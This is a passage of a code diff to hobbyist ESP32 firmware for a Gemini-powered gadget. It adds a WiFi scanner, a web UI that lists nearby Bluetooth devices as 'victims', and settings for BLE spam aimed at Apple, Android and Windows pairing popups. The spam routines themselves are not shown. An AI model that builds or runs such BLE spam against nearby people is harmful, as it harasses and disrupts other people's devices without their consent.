+      `<div class="victim">${sigBar(v.rssi)}📱 ${v.name||v.addr} <span style="color:#aaa">${v.rssi}dBm</span></div>`
+    ).join('');
+  }
+  if(s.wifi&&s.wifi.length){
+    document.getElementById('wifilist').innerHTML=s.wifi.map(w=>
+      `<div class="victim">${sigBar(w.rssi)}${w.enc?'🔒':'🔓'} ${w.ssid||'(hidden)'} <span style="color:#aaa">ch${w.ch} ${w.rssi}dBm</span></div>`
+    ).join('');
   }
 }
 async function send(){const t=q.value.trim();if(!t||busy)return;q.value='';add('u',t);busy=true;sb.disabled=true;
@@ -588,16 +786,20 @@ if(s.error){w.className='m e';w.textContent='خطأ: '+s.error}else w.textConten
 q.addEventListener('keydown',e=>{if(e.key==='Enter')send()});
 function mood(m){fetch('/api/mood?m='+m)}
 function say(){const t=document.getElementById('t');fetch('/api/say?t='+encodeURIComponent(t.value));t.value=''}
-async function chaos(on){
-  await fetch('/api/chaos?on='+(on?'1':'0'));
+async function chaos(on){await fetch('/api/chaos?on='+(on?'1':'0'));const s=await st();if(s)updateUI(s);}
+async function wifiScan(){
+  document.getElementById('wifilist').innerHTML='🔍 جاري المسح...';
+  await fetch('/api/wifi_scan');
+  await new Promise(x=>setTimeout(x,4000));
   const s=await st();if(s)updateUI(s);
 }
+async function setSpam(t){await fetch('/api/spam_type?t='+t);}
 setInterval(async()=>{const s=await st();if(s)updateUI(s);},3000);
 init();</script></div></body></html>)HTML";
 
 String settingsForm(bool setup){
   String h=FPSTR(PAGE_HEAD);
-  h+=setup?"<div class='s'>إعداد جارفس ULTRA</div>":"<div class='s'><a href='/'>رجوع للمحادثة</a></div>";
+  h+=setup?"<div class='s'>إعداد جارفس ULTRA v3.0</div>":"<div class='s'><a href='/'>رجوع للمحادثة</a></div>";
   h+="<form method='POST' action='/save'><div class='card'>";
   h+="<label>شبكة الواي فاي</label>";
   if(setup){
@@ -609,10 +811,19 @@ String settingsForm(bool setup){
   h+="<input id='ss' name='ssid' placeholder='اسم الشبكة' value=\""+htmlEscape(cfgSsid)+"\">";
   h+="<input name='pass' type='password' placeholder='"+String(cfgPass.length()?"الباسورد (فارغ = نفس الباسورد)":"باسورد الواي فاي")+"'>";
   h+="</div><div class='card'><label>مفتاح Gemini API — من aistudio.google.com</label>";
-  h+="<input name='key' type='password' placeholder='"+String(cfgKey.length()?"محفوظ ✓ (فارغ = نفس المفتاح)":"AIza...")+"'>";
-  h+="<label>الموديل</label><input name='model' value=\""+htmlEscape(cfgModel)+"\">";
+  h+="<input name='key' type='password' placeholder='"+String(cfgKey.length()?"محفوظ ✓ (فارغ = نفس المفتاح)":"AQ. أو AIza...")+"'>";
+  h+="<label>الموديل (gemini-2.5-flash أو gemini-1.5-flash)</label>";
+  h+="<input name='model' value=\""+htmlEscape(cfgModel)+"\">";
   h+="<label>اسمك</label><input name='name' value=\""+htmlEscape(cfgName)+"\">";
-  h+="<label>IP جهاز CONSOLE (اختياري)</label><input name='console_ip' placeholder='192.168.1.x' value=\""+htmlEscape(cfgConsoleIP)+"\">";
+  h+="<label>IP جهاز CONSOLE (CYD) — اختياري</label>";
+  h+="<input name='console_ip' placeholder='192.168.69.xxx' value=\""+htmlEscape(cfgConsoleIP)+"\">";
+  h+="<label>نوع BLE SPAM الافتراضي</label>";
+  h+="<select name='spam_type'>";
+  h+="<option value='0'"+String(bleSpamType==0?" selected":"")+" >Apple (AirDrop)</option>";
+  h+="<option value='1'"+String(bleSpamType==1?" selected":"")+" >Android (Fast Pair)</option>";
+  h+="<option value='2'"+String(bleSpamType==2?" selected":"")+" >Windows (Swift Pair)</option>";
+  h+="<option value='3'"+String(bleSpamType==3?" selected":"")+" >الكل (دور)</option>";
+  h+="</select>";
   h+="</div><button style='width:100%'>حفظ وإعادة تشغيل</button></form>";
   if(!setup) h+="<div class='card'><button class='g' style='width:100%' onclick=\"if(confirm('مسح كل الإعدادات؟'))location='/forget'\">مسح كل الإعدادات</button></div>";
   h+="</div></body></html>";
@@ -620,7 +831,9 @@ String settingsForm(bool setup){
 }
 
 void handleSave(){
-  String s=server.arg("ssid"),p=server.arg("pass"),k=server.arg("key"),m=server.arg("model"),n=server.arg("name"),ci=server.arg("console_ip");
+  String s=server.arg("ssid"),p=server.arg("pass"),k=server.arg("key");
+  String m=server.arg("model"),n=server.arg("name"),ci=server.arg("console_ip");
+  String st=server.arg("spam_type");
   s.trim();k.trim();m.trim();n.trim();ci.trim();
   if(s.length()) prefs.putString("ssid",s);
   if(p.length()) prefs.putString("pass",p);
@@ -628,6 +841,7 @@ void handleSave(){
   if(m.length()) prefs.putString("model",m);
   if(n.length()) prefs.putString("name",n);
   if(ci.length()) prefs.putString("console_ip",ci);
+  if(st.length()) prefs.putInt("spam_type",st.toInt());
   String h=FPSTR(PAGE_HEAD);
   h+="<div class='card' style='text-align:center'>✅ انحفظ. جارفس يعيد التشغيل...<br><br>بعد دقيقة: <b dir='ltr'>http://jarvis.local</b></div></div></body></html>";
   server.send(200,"text/html; charset=utf-8",h);
@@ -662,7 +876,16 @@ void setupRoutes(){
     d["mood"]=MOOD_NAMES[mood];d["time"]=clockStr();d["sleeping"]=isSleeping();d["chaos"]=chaosMode;
     // BT victims
     JsonArray va=d["victims"].to<JsonArray>();
-    for(int i=0;i<victimCount;i++){JsonObject v=va.add<JsonObject>();v["name"]=victims[i].name;v["addr"]=victims[i].addr;v["rssi"]=victims[i].rssi;}
+    for(int i=0;i<victimCount;i++){
+      JsonObject v=va.add<JsonObject>();
+      v["name"]=victims[i].name;v["addr"]=victims[i].addr;v["rssi"]=victims[i].rssi;
+    }
+    // WiFi nets
+    JsonArray wa=d["wifi"].to<JsonArray>();
+    for(int i=0;i<wifiNetCount;i++){
+      JsonObject w=wa.add<JsonObject>();
+      w["ssid"]=wifiNets[i].ssid;w["rssi"]=wifiNets[i].rssi;w["ch"]=wifiNets[i].ch;w["enc"]=wifiNets[i].enc;
+    }
     String o;serializeJson(d,o);
     server.send(200,"application/json",o);
   });
@@ -673,6 +896,34 @@ void setupRoutes(){
     bool on=server.arg("on")=="1";
     if(on&&!chaosMode) startChaos();
     else if(!on&&chaosMode) stopChaos();
+    server.send(200,"application/json","{\"ok\":true}");
+  });
+  server.on("/api/wifi_scan",HTTP_GET,[](){
+    // بدء مسح WiFi في الخلفية
+    WiFi.scanNetworks(true, true);
+    showWifiScan=true; wifiScanUntil=millis()+15000;
+    // بعد 4 ثواني خذ النتائج
+    server.send(200,"application/json","{\"ok\":true,\"scanning\":true}");
+  });
+  server.on("/api/spam_type",HTTP_GET,[](){
+    int t=server.arg("t").toInt();
+    if(t>=0&&t<=3){bleSpamType=t;prefs.putInt("spam_type",t);}
+    server.send(200,"application/json","{\"ok\":true}");
+  });
+  // CONSOLE API — جارفس يتلقى أوامر من CONSOLE
+  server.on("/api/console_cmd",HTTP_POST,[](){
+    String body=server.arg("plain");
+    JsonDocument d;
+    if(!deserializeJson(d,body)){
+      const char *cmd=d["cmd"];
+      if(cmd){
+        String c=String(cmd);
+        if(c=="chaos_on"&&!chaosMode) startChaos();
+        else if(c=="chaos_off"&&chaosMode) stopChaos();
+        else if(c=="mood") setMood(moodFromName(d["mood"]|"normal"),15000);
+        else if(c=="say") showBubble(asciiOnly(d["text"]|""),8000);
+      }
+    }
     server.send(200,"application/json","{\"ok\":true}");
   });
   server.onNotFound([](){
@@ -713,10 +964,11 @@ const char *FACT_PROMPTS[]={
   "Tell me one surprising fact about Baghdad or ancient Mesopotamia.",
   "Tell me one amazing fact about space that most people don't know.",
   "Give me a clever life insight in one sentence.",
+  "What is happening in my CHAOS MODE right now? Tell me dramatically.",
 };
 
 void onShort(bool left){
-  bool wasSleeping=isSleeping();touch();infoUntil=0;
+  bool wasSleeping=isSleeping();touch();infoUntil=0;showWifiScan=false;
   if(left){
     setMood(M_HAPPY,5000);
     if(wasSleeping) showBubble("Awake! Hello "+asciiOnly(cfgName.length()?cfgName:String("Jka")),4000);
@@ -727,8 +979,20 @@ void onShort(bool left){
 }
 void onLong(bool left){
   touch();
-  if(left){if(!askAI(FACT_PROMPTS[random(4)])) showBubble(apMode?"Setup WiFi first":"Thinking already...",3000);}
-  else{infoUntil=millis()+8000;}
+  if(left){
+    if(!askAI(FACT_PROMPTS[random(5)])) showBubble(apMode?"Setup WiFi first":"Thinking already...",3000);
+  } else {
+    // RIGHT long: دور بين Info و WiFi Scan
+    if(showWifiScan){ showWifiScan=false; infoUntil=millis()+8000; }
+    else if(millis()<infoUntil){ infoUntil=0; }
+    else {
+      // ابدأ WiFi scan
+      WiFi.scanNetworks(true, true);
+      showWifiScan=true; wifiScanUntil=millis()+15000;
+      showBubble("Scanning WiFi...",2000);
+      // بعد 4 ثواني خذ النتائج
+    }
+  }
 }
 
 void pollBtn(Btn &b,bool left){
@@ -751,6 +1015,19 @@ void pollBoth(){
   if((!l||!r)&&bothDown){bothDown=false;}
 }
 
+// ─── WiFi Scan collector (non-blocking) ───────────────────────
+void collectWifiScan(){
+  int n=WiFi.scanComplete();
+  if(n==WIFI_SCAN_RUNNING) return;
+  if(n>=0){
+    wifiNetCount=0;
+    for(int i=0;i<n&&i<WIFI_MAX;i++){
+      wifiNets[wifiNetCount++]={WiFi.SSID(i),WiFi.RSSI(i),(uint8_t)WiFi.channel(i),WiFi.encryptionType(i)!=WIFI_AUTH_OPEN};
+    }
+    WiFi.scanDelete();
+  }
+}
+
 // ─── Setup / Loop ─────────────────────────────────────────────
 void setup(){
   Serial.begin(115200);
@@ -767,12 +1044,14 @@ void setup(){
     gfx->setTextColor(C_ACC);gfx->setTextSize(2);gfx->setCursor(20,55);gfx->print("Settings reset");
     gfx->flush();delay(1500);
   }
-  cfgSsid      =prefs.getString("ssid","");
-  cfgPass      =prefs.getString("pass","");
-  cfgKey       =prefs.getString("key","");
-  cfgModel     =prefs.getString("model","gemini-2.5-flash");
-  cfgName      =prefs.getString("name","Jka");
-  cfgConsoleIP =prefs.getString("console_ip","");
+  cfgSsid      = prefs.getString("ssid","");
+  cfgPass      = prefs.getString("pass","");
+  cfgKey       = prefs.getString("key", DEFAULT_GEMINI_KEY);
+  if(!prefs.isKey("key")) prefs.putString("key", cfgKey);
+  cfgModel     = prefs.getString("model", DEFAULT_MODEL);
+  cfgName      = prefs.getString("name","Jka");
+  cfgConsoleIP = prefs.getString("console_ip","");
+  bleSpamType  = prefs.getInt("spam_type", 3);
 
   memLoad();
 
@@ -786,7 +1065,9 @@ void setup(){
     configTzTime("<+03>-3","pool.ntp.org","time.google.com");
     MDNS.begin("jarvis");MDNS.addService("http","tcp",80);
     setMood(M_HAPPY,4000);
-    showBubble(cfgKey.length()?"ULTRA online. jarvis.local":"Add AI key: jarvis.local/settings",7000);
+    showBubble(cfgKey.length()?"ULTRA v3.0 online! jarvis.local":"Add AI key: jarvis.local/settings",7000);
+    // مسح WiFi أولي
+    WiFi.scanNetworks(true, true);
   } else {
     startAP();
   }
@@ -794,7 +1075,7 @@ void setup(){
   setupRoutes();server.begin();
 }
 
-uint32_t lastFrame=0,lastWifiCheck=0;
+uint32_t lastFrame=0,lastWifiCheck=0,lastScanCollect=0;
 
 void loop(){
   if(apMode) dns.processNextRequest();
@@ -807,5 +1088,9 @@ void loop(){
   if(moodUntil&&now>moodUntil){mood=M_NORMAL;moodUntil=0;}
   if(!apMode&&now-lastWifiCheck>10000){lastWifiCheck=now;if(WiFi.status()!=WL_CONNECTED)WiFi.reconnect();}
   if(chaosMode) chaosTick();
+
+  // جمع نتائج WiFi scan
+  if(now-lastScanCollect>1000){ lastScanCollect=now; collectWifiScan(); }
+
   if(now-lastFrame>=33){lastFrame=now;render();}
 }
